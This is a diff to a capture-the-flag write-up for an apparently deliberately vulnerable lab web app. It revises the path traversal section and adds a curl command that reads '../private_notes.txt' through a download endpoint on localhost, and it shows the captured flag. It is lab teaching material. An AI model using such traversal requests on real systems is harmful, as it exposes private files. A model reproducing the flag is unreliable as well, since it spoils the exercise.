@@ -247,9 +247,8 @@ Flag: FLAG{th3_und3rsc0r3_sl4sh_kn0ws_th3_w4y}
 > ### [Read the full breach write-up — exploit, impact & remediation →](09-lfi-path-traversal/explanation.md)
 
 The `/project` page source refers to `/projects/download` and
-`faq_darkly.pdf`. Requesting `/etc/passwd` returns 403. A naive `../`
-traversal returns 404. The `/backup` response headers reveal the backup
-layout:
+`faq_darkly.pdf`. Requesting `/etc/passwd` returns 403. The `/backup`
+response headers reveal the backup layout:
 
 ```text
 x-backup-schedule: daily@03:00
@@ -258,11 +257,17 @@ x-backup-exclude: data/private_notes.txt
 x-last-backup: 2024-12-01T03:00:00Z
 ```
 
-The excluded name is `private_notes.txt`. An initial traversal is forbidden.
-Changing the depth reaches the file and returns the flag:
+The excluded name is `private_notes.txt`. With a student session, a request
+for `../private_notes.txt` returns the file and the flag:
+
+```bash
+curl -i -H "Referer: http://localhost:4942/projects" \
+  -H "Cookie: session=<student session>" \
+  "http://localhost:4942/projects/download?file=../private_notes.txt"
+```
 
 <p align="center">
-  <img src="09-lfi-path-traversal/Resources/lfi8.png" alt="App Screenshot" width="800">
+  <img src="09-lfi-path-traversal/Resources/lfi8.png" alt="App Screenshot" width="900">
 </p>
 
 ```text
